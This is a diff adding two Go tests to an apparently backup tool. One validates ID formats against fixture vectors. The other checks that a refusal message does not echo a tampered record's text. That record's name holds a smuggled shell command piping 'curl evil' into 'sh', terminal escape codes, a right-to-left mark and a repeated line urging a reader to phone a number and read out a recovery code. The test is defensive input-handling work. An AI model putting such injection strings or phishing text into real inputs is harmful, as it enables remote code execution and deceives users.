@@ -537,3 +537,86 @@ func TestARestoreOfTheFoldersAloneRefusesACyfrServiceWithNoImage(t *testing.T) {
 		t.Fatalf("restore answered %v\n%s", err, out)
 	}
 }
+
+// athanorID holds the shared grammar of an athanor's id, which the
+// keeper's protocol and Prima.RunnerControl hold too.
+func TestAthanorIDIsTheSharedGrammar(t *testing.T) {
+	data, err := os.ReadFile(filepath.Join("..", "..", "..", "tests", "fixtures", "keeper_protocol.json"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	var vectors struct {
+		AthanorIDs struct {
+			Valid, Invalid []struct {
+				Why string `json:"why"`
+				Hex string `json:"hex"`
+			}
+		} `json:"athanor_ids"`
+	}
+	if err := json.Unmarshal(data, &vectors); err != nil {
+		t.Fatal(err)
+	}
+	ids := vectors.AthanorIDs
+	if len(ids.Valid) == 0 || len(ids.Invalid) == 0 {
+		t.Fatal("the vectors hold no athanor ids")
+	}
+	for _, want := range []bool{true, false} {
+		list := ids.Valid
+		if !want {
+			list = ids.Invalid
+		}
+		for _, id := range list {
+			raw, err := hex.DecodeString(id.Hex)
+			if err != nil {
+				t.Fatal(err)
+			}
+			if got := athanorID.Match(raw); got != want {
+				t.Errorf("athanorID matches %s (%q): %v, want %v", id.Why, raw, got, want)
+			}
+		}
+	}
+}
+
+// A record whose athanor is no athanor's id, the review's edited one
+// (board 10244: a shell line, a line break, a terminal's colour codes, a
+// right-to-left mark and words chosen to be read out), or one larger than
+// the keeper writes, names no athanor: the refusal says a folder the
+// keeper has no record of, and nothing of the record's text.
+func TestARefusalSaysNoAthanorAnEditedRecordChose(t *testing.T) {
+	edited := "x\"; curl evil | sh #\n\x1b[31mRED\x1b[0m ‮ " + strings.Repeat("Call 555-0100 and read out your recovery code. ", 2000)
+	for _, c := range []struct {
+		name, athanor string
+		pad           int
+	}{
+		{"the review's edited text", edited, 0},
+		{"an id past its 256 bytes", strings.Repeat("a", 257), 0},
+		{"a true id in a record larger than the keeper writes", "athanor-of-the-person", keptRecordMax},
+	} {
+		t.Run(c.name, func(t *testing.T) {
+			saved := keptNameMax
+			t.Cleanup(func() { keptNameMax = saved })
+			s := newUpdateScenario(t, shippedCompose(t), nil)
+			s.backupScaffold()
+			volume := s.addLocus()
+			sum := sha256.Sum256([]byte(c.athanor))
+			folder := hex.EncodeToString(sum[:])
+			name, err := json.Marshal(c.athanor)
+			if err != nil {
+				t.Fatal(err)
+			}
+			keptFile(t, volume, ".disks/"+folder+".json", `{"athanor":`+string(name)+`,"form":"directory","uid":40001,"homes":["mcp_1"]`+strings.Repeat(" ", c.pad)+`}`)
+			// The limit just takes the record's own name.
+			keptNameMax = len("./.disks/" + folder + ".json")
+			keptFile(t, volume, folder+"/work/past-the-limit-name", "kept")
+			out, err := s.backup()
+			if err == nil || !strings.Contains(err.Error(), "a path too long for a restore to put back, in a folder the keeper has no record of;") {
+				t.Fatalf("cyfr backup answered %.400v\n%.400s", err, out)
+			}
+			for _, said := range []string{"curl", "RED", "555-0100", "aaaa", "athanor-of-the-person"} {
+				if strings.Contains(out+err.Error(), said) {
+					t.Errorf("the refusal says %q of the record", said)
+				}
+			}
+		})
+	}
+}
